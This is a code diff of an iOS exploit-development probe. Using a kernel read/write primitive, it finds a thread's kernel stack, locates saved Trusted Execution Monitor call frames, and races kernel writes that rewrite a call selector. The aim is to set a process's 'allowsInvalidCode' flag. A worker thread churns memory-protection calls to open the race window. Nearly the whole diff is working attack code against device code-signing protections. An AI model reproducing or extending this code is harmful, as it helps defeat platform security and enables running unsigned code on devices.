@@ -128,14 +128,19 @@ void DemoRunSbxKrw(void (^completion)(BOOL passed)) {
 #import <pthread.h>
 #import <mach/mach.h>
 #import <sys/mman.h>
-#import <sys/wait.h>
+#import <sys/stat.h>
+#import <fcntl.h>
 #import <sys/signal.h>
 #import <errno.h>
 #import <unistd.h>
 #import <stdatomic.h>
 
-extern int ptrace(int request, pid_t pid, void* addr, int data);
+#ifndef MAP_JIT
+#define MAP_JIT 0x0800
+#endif
+
 extern int csops(pid_t pid, unsigned int ops, void* useraddr, size_t usersize);
+extern kern_return_t vm_protect(vm_map_t target_task, vm_address_t address, vm_size_t size, boolean_t set_maximum, vm_prot_t new_protection);
 
 #define TXMP1_LOG(fmt, ...) do { \
     NSString* _l = [NSString stringWithFormat:(fmt), ##__VA_ARGS__]; \
@@ -164,97 +169,131 @@ static volatile uint64_t gEPort = 0;
 static volatile uint64_t gEVA = 0;
 static volatile uint64_t gECycles = 0;
 static volatile uint64_t gETid64 = 0;
-static volatile int gEMpFail = 0;
 
-static void* P1gWorker(void* arg) {
+static void* P1hWorker(void* arg) {
     (void)arg;
     gEPort = (uint64_t)pthread_mach_thread_np(pthread_self());
     uint64_t tid = 0;
     pthread_threadid_np(pthread_self(), &tid);
     gETid64 = tid;
-    void* p = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
-    TXMP1_LOG(@"worker mmap p=%p tid=%llu port=%#llx errno=%d", p, (unsigned long long)tid, gEPort, errno);
-    if (p == MAP_FAILED) { gEStage = -1; return NULL; }
-    gEVA = (uint64_t)p;
+
+    // 1. Anonymous private page
+    void* pAnon = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
+    // 2. Private file-backed executable mapping of our own main binary (gets real cs / PROT_EXEC entry flags)
+    void* pFile = MAP_FAILED;
+    int fd = -1;
+    NSString* exePath = [[NSBundle mainBundle] executablePath];
+    if (exePath) fd = open(exePath.UTF8String, O_RDONLY);
+    if (fd >= 0) {
+        off_t off = (off_t)(0x20000 & ~0x3fff);
+        pFile = mmap(NULL, 0x10000, PROT_READ | PROT_EXEC, MAP_PRIVATE, fd, off);
+        if (pFile == MAP_FAILED) {
+            pFile = mmap(NULL, 0x10000, PROT_READ, MAP_PRIVATE, fd, off);
+        }
+    }
+    // 3. MAP_JIT probe (do NOT execute anything from it; only check mapping/prot behavior)
+    void* pJit = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE | PROT_EXEC, MAP_PRIVATE | MAP_ANON | MAP_JIT, -1, 0);
+    int jitErr = errno;
+    TXMP1_LOG(@"worker maps anon=%p file=%p jit=%p jitErr=%d fd=%d filePage=%p", pAnon, pFile, pJit, jitErr, fd,
+              pFile != MAP_FAILED ? (void*)((uint64_t)pFile + 0x8000) : NULL);
+
+    // Reserve 1MB fixed hint region for MAP_FIXED churn so it never touches other app allocations.
+    uint8_t* reserve = (uint8_t*)mmap(NULL, 0x100000, PROT_NONE, MAP_PRIVATE | MAP_ANON, -1, 0);
+    uintptr_t churnAddr = 0;
+    if (reserve != MAP_FAILED) churnAddr = (uintptr_t)((uint64_t)reserve & ~0x3fffULL);
+
+    gEVA = (uint64_t)pAnon;
     gEStage = 1;
     uint64_t cyc = 0;
     while (!gEStop) {
         if (gEStage == 10 || gEStage == 1) {
-            if (mprotect(p, 0x4000, PROT_READ | PROT_EXEC) != 0) gEMpFail++;
-            if (mprotect(p, 0x4000, PROT_READ | PROT_WRITE) != 0) gEMpFail++;
+            // A. file-backed executable page protection toggles (strongest cs-associate trigger)
+            if (pFile != MAP_FAILED) {
+                void* fp = (void*)((uint64_t)pFile + 0x8000);
+                mprotect(fp, 0x4000, PROT_READ);
+                mprotect(fp, 0x4000, PROT_READ | PROT_EXEC);
+                mprotect(fp, 0x4000, PROT_READ | PROT_WRITE);
+            }
+            // B. anonymous page mprotect + Mach vm_protect
+            if (pAnon != MAP_FAILED) {
+                mprotect(pAnon, 0x4000, PROT_READ | PROT_EXEC);
+                vm_protect(mach_task_self(), (vm_address_t)pAnon, 0x4000, 0, PROT_READ | PROT_WRITE);
+                mprotect(pAnon, 0x4000, PROT_READ | PROT_WRITE);
+            }
+            // C. MAP_JIT page mprotect if mapped
+            if (pJit != MAP_FAILED) {
+                mprotect(pJit, 0x4000, PROT_READ | PROT_EXEC);
+                mprotect(pJit, 0x4000, PROT_READ | PROT_WRITE);
+            }
+            // D. MAP_FIXED mmap/munmap churn (triggers pmap enter/remove TXM selectors)
+            if (churnAddr) {
+                void* q = mmap((void*)churnAddr, 0x4000, PROT_READ | PROT_EXEC, MAP_PRIVATE | MAP_ANON | MAP_FIXED, -1, 0);
+                if (q != MAP_FAILED) {
+                    mprotect((void*)churnAddr, 0x4000, PROT_READ);
+                    munmap((void*)churnAddr, 0x4000);
+                }
+            }
             cyc++;
-            if ((cyc & 0x3f) == 0) gECycles = cyc;
+            if ((cyc & 0xf) == 0) gECycles = cyc;
         } else {
             usleep(1000);
         }
     }
     gECycles = cyc;
-    munmap(p, 0x4000);
+    if (churnAddr) {
+        // ensure churn slot unmapped before munmap of whole reserve block
+        munmap((void*)churnAddr, 0x4000);
+        munmap((void*)reserve, 0x100000);
+    }
+    if (pJit != MAP_FAILED) munmap(pJit, 0x4000);
+    if (pFile != MAP_FAILED) munmap(pFile, 0x10000);
+    if (fd >= 0) close(fd);
+    if (pAnon != MAP_FAILED) munmap(pAnon, 0x4000);
     return NULL;
 }
 
-static uint64_t P1gScanStack(uint64_t ksBase, uint64_t txmAS, uint64_t va) {
+typedef struct {
+    uint32_t off;
+    uint32_t sel;
+    uint32_t na;
+    uint32_t d;
+    int hits;
+} P1hCand;
+
+static int P1hCollectCandidates(uint64_t ksBase, uint64_t txmAS, P1hCand* list, int maxList) {
     uint8_t* buf = (uint8_t*)malloc(0x4000);
     memset(buf, 0, 0x4000);
     BOOL ok = krw_kreadbuf(ksBase, buf, 0x4000) == KRWStatusOK;
-    if (!ok) { free(buf); TXMP1_LOG(@"stack kreadbuf failed at %#llx", (unsigned long long)ksBase); return 0; }
-    uint64_t best = 0;
-    int strongHits = 0;
-    int sel2aCount = 0;
-    for (uint32_t o = 0; o + 0x10 <= 0x4000; o += 4) {
-        if (*(uint32_t*)(buf + o) == 0x2a) sel2aCount++;
-    }
-    for (uint32_t o = 0; o + 0x30 <= 0x4000; o += 8) {
-        uint64_t a1 = *(uint64_t*)(buf + o + 8);
-        uint64_t a2 = *(uint64_t*)(buf + o + 16);
-        uint64_t a0 = *(uint64_t*)(buf + o);
-        if (a1 == va && a2 == 0x4000) {
-            uint32_t sel = *(uint32_t*)(buf + o + 0x20);
-            uint32_t na = *(uint32_t*)(buf + o + 0x2c);
-            TXMP1_LOG(@"strong stack cand: caller_sp=%#llx p=%#llx off=%#x a0=%#llx (txmAS=%#llx) sel=%u na=%u",
-                      (unsigned long long)(ksBase + o), (unsigned long long)(ksBase + o + 0x20), o,
-                      (unsigned long long)a0, (unsigned long long)txmAS, sel, na);
-            if (a0 == txmAS && (sel == 0x2a || sel == 0x29 || sel == 0x28)) {
-                strongHits++;
-                if (!best) best = ksBase + o + 0x20;
-            }
-        }
-    }
-    if (!best) {
-        int shown = 0;
-        for (uint32_t o = 0x20; o + 0x10 <= 0x4000; o += 8) {
-            uint32_t s = *(uint32_t*)(buf + o);
+    int found = 0;
+    if (ok) {
+        for (uint32_t o = 0x40; o + 0x10 <= 0x4000; o += 8) {
+            uint64_t q0 = *(uint64_t*)(buf + o);
+            uint32_t sel = (uint32_t)(q0 & 0xffffffffULL);
+            uint32_t hi = (uint32_t)(q0 >> 32);
             uint32_t na = *(uint32_t*)(buf + o + 0xc);
-            if (s == 0x2a && na == 3) {
-                uint64_t arg0 = *(uint64_t*)(buf + o - 0x20);
-                uint64_t arg1 = *(uint64_t*)(buf + o - 0x18);
-                if (shown++ < 6) {
-                    TXMP1_LOG(@"generic 0x2a cand p=%#llx off=%#x arg0(-0x20)=%#llx arg1(-0x18)=%#llx va=%#llx",
-                              (unsigned long long)(ksBase + o), o, (unsigned long long)arg0, (unsigned long long)arg1, (unsigned long long)va);
-                }
-                if (!best && (arg1 == va || arg0 == txmAS)) best = ksBase + o;
+            if (sel < 1 || sel > 60 || hi != 0 || na < 1 || na > 7) continue;
+            uint32_t d = (na * 8 + 15) & ~0xfU;
+            if (o < d) continue;
+            uint64_t arg0 = *(uint64_t*)(buf + o - d);
+            if (arg0 != txmAS) continue;
+            if (found < maxList) {
+                list[found].off = o;
+                list[found].sel = sel;
+                list[found].na = na;
+                list[found].d = d;
+                list[found].hits = 1;
+                found++;
             }
         }
     }
-    TXMP1_LOG(@"stack scan base=%#llx sel2aWords=%d strongHits=%d best=%#llx",
-              (unsigned long long)ksBase, sel2aCount, strongHits, (unsigned long long)best);
     free(buf);
-    return best;
+    return found;
 }
 
 void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
     void (^finish)(BOOL) = [completion copy];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
-      TXMP1_LOG(@"TXMP1 PROBE START v1g (safe verified stack only; pre-KRW ptrace PT_TRACE_ME test; race hammer)");
-      uint32_t csOpsPre = 0;
-      csops(getpid(), 0, &csOpsPre, 4);
-      errno = 0;
-      int pr = ptrace(0, getpid(), NULL, 0); // PT_TRACE_ME native XNU path -> cs_allow_invalid
-      int prErr = errno;
-      uint32_t csOpsPost = 0;
-      csops(getpid(), 0, &csOpsPost, 4);
-      TXMP1_LOG(@"pre-KRW ptrace(PT_TRACE_ME,self): ret=%d errno=%d csops before=%#x after=%#x", pr, prErr, csOpsPre, csOpsPost);
-
+      TXMP1_LOG(@"TXMP1 PROBE START v1h (multi-syscall TXM stack finder + arg0==txmAS selector-41 race)");
       int st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
       if (st != KRWStatusOK) {
           TXMP1_LOG(@"krw_init failed cleanly (no panic): %@", krw_last_error());
@@ -286,173 +325,128 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       uint64_t procRO = RCDemoPointerForAccess(TXMP1Read64(selfProc + 0x18));
       uint32_t csflags0 = 0;
       TXMP1Read(procRO + 0x24, &csflags0, 4);
-      uint32_t csOpsFlags0 = 0;
-      csops(getpid(), 0, &csOpsFlags0, 4);
       uint16_t asType24 = 0xffff;
       TXMP1Read(txmAS + 0x24, &asType24, 2);
       uint8_t allow0 = 0;
       TXMP1Read(txmAS + 0x30, &allow0, 1);
-      TXMP1_LOG(@"selfTask=%#llx firstThread=%#llx ctid0=%u map=%#llx pmap=%#llx txmAS=%#llx type24=%u allow0=%u csflags=%#x csops=%#x",
-                (unsigned long long)selfTask, (unsigned long long)firstThread, firstCtid,
-                (unsigned long long)map, (unsigned long long)pmap, (unsigned long long)txmAS,
-                asType24, allow0, csflags0, csOpsFlags0);
+      TXMP1_LOG(@"txmAS=%#llx type24=%u allow0=%u csflags=%#x", (unsigned long long)txmAS, asType24, allow0, csflags0);
 
-      gEStage = 0; gEStop = 0; gEPort = 0; gEVA = 0; gECycles = 0; gETid64 = 0; gEMpFail = 0;
+      gEStage = 0; gEStop = 0; gEPort = 0; gEVA = 0; gECycles = 0; gETid64 = 0;
       pthread_t wth;
-      pthread_create(&wth, NULL, P1gWorker, NULL);
-      for (int i = 0; i < 2000 && gEStage != 1; i++) usleep(1000);
+      pthread_create(&wth, NULL, P1hWorker, NULL);
+      for (int i = 0; i < 3000 && gEStage != 1; i++) usleep(1000);
       __sync_synchronize();
       gEStage = 10;
-      for (int i = 0; i < 2000 && gECycles < 200; i++) usleep(1000);
-      TXMP1_LOG(@"worker pre-scan cycles=%llu mprotectFail=%d", (unsigned long long)gECycles, gEMpFail);
+      for (int i = 0; i < 3000 && gECycles < 50; i++) usleep(1000);
+      uint64_t cycBeforeScan = gECycles;
+      usleep(50000);
+      TXMP1_LOG(@"worker pre-scan cycles before=%llu after50ms=%llu (rate proves loop active)", (unsigned long long)cycBeforeScan, (unsigned long long)gECycles);
 
       uint64_t wThreadPort = 0;
       BOOL rok = RCDemoResolvePortKobject(lay->self_task, (mach_port_t)gEPort, &wThreadPort);
-      TXMP1_LOG(@"port kobject resolve ok=%d wThreadPort=%#llx (worker tid64=%#llx)", rok, (unsigned long long)wThreadPort, (unsigned long long)gETid64);
-
-      uint64_t wThread = 0;
-      uint64_t cur = firstThread;
-      uint64_t seen[64] = {0};
-      int nSeen = 0;
-      uint32_t ttt = lay->thread_task_threads;
-      for (int idx = 0; idx < 64 && cur; idx++) {
-          if (cur < gKmapMin || cur >= gKmapMax || (cur & 7)) { TXMP1_LOG(@"walk stop bad cur=%#llx", (unsigned long long)cur); break; }
-          BOOL already = NO;
-          for (int s = 0; s < nSeen; s++) if (seen[s] == cur) already = YES;
-          if (already) break;
-          seen[nSeen++] = cur;
-
-          uint32_t ctid32 = 0;
-          TXMP1Read(cur + lay->thread_ctid, &ctid32, 4);
-          uint64_t kstackRaw = TXMP1Read64(cur + 0xf0);
-          uint64_t ssRaw = TXMP1Read64(cur + 0x150);
-          uint64_t troOffVal = TXMP1Read64(cur + lay->thread_t_tro);
-          TXMP1_LOG(@"thr[%d] t=%#llx ctid=%u tid64=%#llx f0=%#llx f0canon=%#llx 150=%#llx troField=%#llx troOff=%#x",
-                    idx, (unsigned long long)cur, ctid32, (unsigned long long)TXMP1Read64(cur + lay->thread_ctid),
-                    (unsigned long long)kstackRaw, (unsigned long long)RCDemoPointerForAccess(kstackRaw),
-                    (unsigned long long)ssRaw, (unsigned long long)troOffVal, lay->thread_t_tro);
-
-          if ((gETid64 && (uint32_t)TXMP1Read64(cur + lay->thread_ctid) == (uint32_t)gETid64) ||
-              (gETid64 && ctid32 == (uint32_t)gETid64) || (wThreadPort && cur == wThreadPort)) {
-              wThread = cur;
+      uint64_t ksBase = 0, ssCanon = 0, savedSP = 0, savedPC = 0;
+      if (rok && wThreadPort >= gKmapMin && wThreadPort < gKmapMax) {
+          uint64_t ksRaw = TXMP1Read64(wThreadPort + 0xf0);
+          uint64_t ssRaw = TXMP1Read64(wThreadPort + 0x150);
+          ssCanon = RCDemoPointerForAccess(ssRaw);
+          if ((ksRaw & 0x3fffULL) == 0 && ksRaw >= gKmapMin && ksRaw + 0x4000 <= gKmapMax && ssCanon >= ksRaw && ssCanon < ksRaw + 0x4000) {
+              ksBase = ksRaw;
+              TXMP1Read(ssCanon + 0x60, &savedSP, 8);
+              TXMP1Read(ssCanon + 0x58, &savedPC, 8);
           }
-
-          uint64_t rawNext = TXMP1Read64(cur + ttt);
-          uint64_t c1 = RCDemoPointerForAccess(rawNext);
-          uint64_t nextBase = 0;
-          if (c1 >= gKmapMin && c1 < gKmapMax) {
-              // c1 is list-linked thread link field inside a live thread struct -> reading it is mapped-safe.
-              uint64_t tro1 = RCDemoPointerForAccess(TXMP1Read64(c1 + lay->thread_t_tro - ttt + ttt));
-              (void)tro1;
-              // For LIST_ENTRY next pointing to &next->task_threads (or queue pointing to next base):
-              // test both candidate bases by checking ctid nonzero and alignment plausibility only after reading link.
-          }
-          // Standard XNU task_threads is queue_chain_t/list_entry: check prev link consistency.
-          if (c1 >= gKmapMin && c1 < gKmapMax) {
-              uint64_t prevOfNext = TXMP1Read64(c1 + 8); // le_prev if c1 points to link field
-              uint64_t prevCan = RCDemoPointerForAccess(prevOfNext);
-              if (prevCan == (cur + ttt)) {
-                  nextBase = c1 - ttt; // c1 = &next_thread->task_threads
-              } else {
-                  uint64_t prevAtThreadPlus8 = TXMP1Read64(c1 + ttt + 8);
-                  uint64_t prevCan2 = RCDemoPointerForAccess(prevAtThreadPlus8);
-                  if (prevCan2 == (cur + ttt)) nextBase = c1; // c1 = next_thread base (link offset ttt inside)
-              }
-          }
-          if (nextBase && nextBase >= gKmapMin && nextBase < gKmapMax) {
-              // self-check thread_ro owner when tro pointer canonicalizes into kernel space
-              uint64_t troP = RCDemoPointerForAccess(TXMP1Read64(nextBase + lay->thread_t_tro));
-              if (!(troP >= gKmapMin && troP < gKmapMax)) { nextBase = 0; }
-          }
-          if (!nextBase || nextBase == firstThread) break;
-          cur = nextBase;
       }
-      TXMP1_LOG(@"worker thread match=%#llx portKobj=%#llx nWalked=%d", (unsigned long long)wThread, (unsigned long long)wThreadPort, nSeen);
+      TXMP1_LOG(@"wThreadPort=%#llx ok=%d ksBase=%#llx ssCanon=%#llx savedSP=%#llx savedPC=%#llx",
+                (unsigned long long)wThreadPort, rok, (unsigned long long)ksBase, (unsigned long long)ssCanon,
+                (unsigned long long)savedSP, (unsigned long long)savedPC);
 
-      // Also verify wThreadPort directly as thread_t candidate by comparing its fields against list-walked thread.
-      uint64_t targetT = wThread ? wThread : 0;
-      uint64_t pAddr = 0;
-      uint64_t va = gEVA;
-      uint64_t tChoices[2] = {targetT, wThreadPort};
-      for (int ti = 0; ti < 2; ti++) {
-          uint64_t tObj = tChoices[ti];
-          if (!tObj || tObj < gKmapMin || tObj >= gKmapMax) continue;
-          // Only read within first 0x600 bytes (thread struct size > 0x600, same mapped zone page).
-          uint64_t ksRaw = TXMP1Read64(tObj + 0xf0);
-          uint64_t ssRaw = TXMP1Read64(tObj + 0x150);
-          uint64_t ksBase = ksRaw & 0xffffffffffffc000ULL; // raw is plain str x1, not PAC'd
-          uint64_t ssCanon = RCDemoPointerForAccess(ssRaw);
-          BOOL alignOK = (ksRaw & 0x3fffULL) == 0;
-          BOOL containOK = (ssCanon >= ksRaw && ssCanon < ksRaw + 0x4000ULL);
-          TXMP1_LOG(@"tObj[%d]=%#llx ksRaw(+f0)=%#llx alignOK=%d ssCanon=%#llx containOK=%d",
-                    ti, (unsigned long long)tObj, (unsigned long long)ksRaw, alignOK, (unsigned long long)ssCanon, containOK);
-          if (!alignOK || !containOK || ksRaw < gKmapMin || ksRaw + 0x4000 > gKmapMax) {
-              // log nonzero qwords in first 0x600 bytes (within thread struct, no deref of targets)
-              NSString* line1 = @"";
-              int cnt = 0;
-              for (uint32_t off = 0; off < 0x600; off += 8) {
-                  uint64_t v = TXMP1Read64(tObj + off);
-                  if (v != 0 && (off >= 0xd0 && off <= 0x200)) {
-                      line1 = [line1 stringByAppendingFormat:@"%x:%#llx ", off, v];
-                      cnt++;
+      P1hCand agg[128]; int nAgg = 0;
+      for (int snap = 0; snap < 4 && ksBase; snap++) {
+          P1hCand cur[128];
+          int n = P1hCollectCandidates(ksBase, txmAS, cur, 128);
+          TXMP1_LOG(@"snapshot %d: found %d arg0==txmAS candidates", snap, n);
+          for (int i = 0; i < n; i++) {
+              BOOL foundExisting = NO;
+              for (int j = 0; j < nAgg; j++) {
+                  if (agg[j].off == cur[i].off) {
+                      agg[j].hits++;
+                      foundExisting = YES;
+                      break;
                   }
               }
-              TXMP1_LOG(@"tObj[%d] qwords 0xd0..0x200 (cnt=%d): %@", ti, cnt, line1);
-              continue;
+              if (!foundExisting && nAgg < 128) agg[nAgg++] = cur[i];
           }
-          pAddr = P1gScanStack(ksBase, txmAS, va);
-          if (pAddr) break;
+          usleep(30000);
       }
-      TXMP1_LOG(@"selected pAddr=%#llx", (unsigned long long)pAddr);
+      for (int i = 0; i < nAgg; i++) {
+          uint64_t p = ksBase + agg[i].off;
+          uint64_t liveQ0 = TXMP1Read64(p);
+          uint32_t liveSel = (uint32_t)(liveQ0 & 0xffffffffULL);
+          uint32_t liveNa = 0;
+          TXMP1Read(p + 0xc, &liveNa, 4);
+          uint64_t c1 = TXMP1Read64(p - agg[i].d + 8);
+          uint64_t c2 = TXMP1Read64(p - agg[i].d + 16);
+          TXMP1_LOG(@"cand p=%#llx off=%#x snapHits=%d initSel=%u liveSel=%u na=%u (liveNa=%u) d=%u cs[1]=%#llx cs[2]=%#llx",
+                    (unsigned long long)p, agg[i].off, agg[i].hits, agg[i].sel, liveSel, agg[i].na, liveNa, agg[i].d,
+                    (unsigned long long)c1, (unsigned long long)c2);
+      }
+
+      // Pick candidate with most snapshot hits, na 1..7, and still showing a plausible selector in 1..60 (or 0x29) with arg0==txmAS.
+      uint64_t pAddr = 0;
+      uint64_t origP0 = 0;
+      int bestScore = -1;
+      for (int i = 0; i < nAgg; i++) {
+          uint64_t p = ksBase + agg[i].off;
+          uint64_t q0 = TXMP1Read64(p);
+          uint32_t s = (uint32_t)(q0 & 0xffffffffULL);
+          uint32_t h = (uint32_t)(q0 >> 32);
+          uint32_t na = 0; TXMP1Read(p + 0xc, &na, 4);
+          if (h == 0 && na >= 1 && na <= 7 && (s >= 1 && s <= 60)) {
+              uint64_t arg0 = TXMP1Read64(p - agg[i].d);
+              if (arg0 == txmAS) {
+                  int score = agg[i].hits * 100 - (int)s; // prefer multi-snapshot hits and higher original selector distance not relevant
+                  if (score > bestScore) { bestScore = score; pAddr = p; origP0 = q0; }
+              }
+          }
+      }
+      TXMP1_LOG(@"selected pAddr=%#llx origP0=%#llx type24=%u allow0=%u", (unsigned long long)pAddr, origP0, asType24, allow0);
 
       BOOL hit = NO;
       uint64_t wOK = 0, wTry = 0;
       uint8_t allowAfter = allow0;
-      if (pAddr) {
-          uint64_t origP0 = TXMP1Read64(pAddr);
-          uint32_t naNow = 0, selNow = 0;
-          TXMP1Read(pAddr, &selNow, 4);
-          TXMP1Read(pAddr + 0xc, &naNow, 4);
-          TXMP1_LOG(@"pre-race [p]=%#llx selNow=%u naNow=%u txmType24=%u allow0=%u", origP0, selNow, naNow, asType24, allow0);
-          uint32_t lowSel = (uint32_t)(origP0 & 0xffffffffULL);
-          BOOL safeSlot = (lowSel >= 0x28 && lowSel <= 0x2d) && (naNow >= 1 && naNow <= 7) && (asType24 != 1);
-          if (safeSlot) {
-              uint64_t modVal = (origP0 & 0xffffffff00000000ULL) | 0x29ULL;
-              struct timespec tsStart, tsNow, tsLog;
-              clock_gettime(CLOCK_MONOTONIC, &tsStart);
-              tsLog = tsStart;
-              while (1) {
-                  for (int i = 0; i < 128; i++) {
-                      wTry++;
-                      if (krw_kwrite64_exact_noreadback(pAddr, modVal) == KRWStatusOK) wOK++;
-                  }
-                  uint8_t ab = 0;
-                  if (krw_kreadbuf(txmAS + 0x30, &ab, 1) == KRWStatusOK) {
-                      if (ab & 1) {
-                          hit = YES;
-                          allowAfter = ab;
-                          TXMP1_LOG(@"RACE HIT DETECTED! allowsInvalidCode byte=%u after wOK=%llu (wTry=%llu) mprotectCycles=%llu",
-                                    ab, (unsigned long long)wOK, (unsigned long long)wTry, (unsigned long long)gECycles);
-                          break;
-                      }
-                  }
-                  clock_gettime(CLOCK_MONOTONIC, &tsNow);
-                  double elapsed = (double)(tsNow.tv_sec - tsStart.tv_sec) + (double)(tsNow.tv_nsec - tsStart.tv_nsec) / 1e9;
-                  double sinceLog = (double)(tsNow.tv_sec - tsLog.tv_sec) + (double)(tsNow.tv_nsec - tsLog.tv_nsec) / 1e9;
-                  if (sinceLog >= 1.0) {
-                      uint64_t liveP = TXMP1Read64(pAddr);
-                      tsLog = tsNow;
-                      TXMP1_LOG(@"race t=%.2fs wOK=%llu wTry=%llu liveP=%#llx allowByte=%u cyc=%llu mpFail=%d",
-                                elapsed, (unsigned long long)wOK, (unsigned long long)wTry, (unsigned long long)liveP,
-                                ab, (unsigned long long)gECycles, gEMpFail);
-                  }
-                  if (elapsed >= 10.0) {
-                      TXMP1_LOG(@"race window ended (10s) wOK=%llu wTry=%llu allowByte=%u", (unsigned long long)wOK, (unsigned long long)wTry, ab);
+      if (pAddr && (origP0 >> 32) == 0 && asType24 != 1) {
+          uint64_t modVal = (origP0 & 0xffffffff00000000ULL) | 0x29ULL;
+          struct timespec tsStart, tsNow, tsLog;
+          clock_gettime(CLOCK_MONOTONIC, &tsStart);
+          tsLog = tsStart;
+          while (1) {
+              for (int i = 0; i < 128; i++) {
+                  wTry++;
+                  if (krw_kwrite64_exact_noreadback(pAddr, modVal) == KRWStatusOK) wOK++;
+              }
+              uint8_t ab = 0;
+              if (krw_kreadbuf(txmAS + 0x30, &ab, 1) == KRWStatusOK) {
+                  if (ab & 1) {
+                      hit = YES;
+                      allowAfter = ab;
+                      TXMP1_LOG(@"RACE HIT DETECTED! allowsInvalidCode byte=%u after wOK=%llu (wTry=%llu) mprotectCycles=%llu",
+                                ab, (unsigned long long)wOK, (unsigned long long)wTry, (unsigned long long)gECycles);
                       break;
                   }
               }
-          } else {
-              TXMP1_LOG(@"race skipped: slot failed safety checks");
+              clock_gettime(CLOCK_MONOTONIC, &tsNow);
+              double elapsed = (double)(tsNow.tv_sec - tsStart.tv_sec) + (double)(tsNow.tv_nsec - tsStart.tv_nsec) / 1e9;
+              double sinceLog = (double)(tsNow.tv_sec - tsLog.tv_sec) + (double)(tsNow.tv_nsec - tsLog.tv_nsec) / 1e9;
+              if (sinceLog >= 1.0) {
+                  uint64_t liveP = TXMP1Read64(pAddr);
+                  tsLog = tsNow;
+                  TXMP1_LOG(@"race t=%.2fs wOK=%llu wTry=%llu liveP=%#llx allowByte=%u cyc=%llu",
+                            elapsed, (unsigned long long)wOK, (unsigned long long)wTry, (unsigned long long)liveP,
+                            ab, (unsigned long long)gECycles);
+              }
+              if (elapsed >= 12.0) {
+                  TXMP1_LOG(@"race window ended (12s) wOK=%llu wTry=%llu allowByte=%u", (unsigned long long)wOK, (unsigned long long)wTry, ab);
+                  break;
+              }
           }
       }
 
@@ -461,11 +455,10 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       pthread_join(wth, NULL);
 
       TXMP1Read(txmAS + 0x30, &allowAfter, 1);
-      uint32_t csAfter = 0, csOpsAfter = 0;
+      uint32_t csAfter = 0;
       TXMP1Read(procRO + 0x24, &csAfter, 4);
-      csops(getpid(), 0, &csOpsAfter, 4);
-      TXMP1_LOG(@"POST race: mprotect cycles=%llu wOK=%llu allowByte after=%u (was %u) csflags=%#x csops=%#x hit=%d",
-                (unsigned long long)gECycles, (unsigned long long)wOK, allowAfter, allow0, csAfter, csOpsAfter, hit);
+      TXMP1_LOG(@"POST race: cycles=%llu wOK=%llu allowByte after=%u (was %u) csflags=%#x hit=%d",
+                (unsigned long long)gECycles, (unsigned long long)wOK, allowAfter, allow0, csAfter, hit);
 
       int ds = krw_deinit();
       TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d PASS", ds);
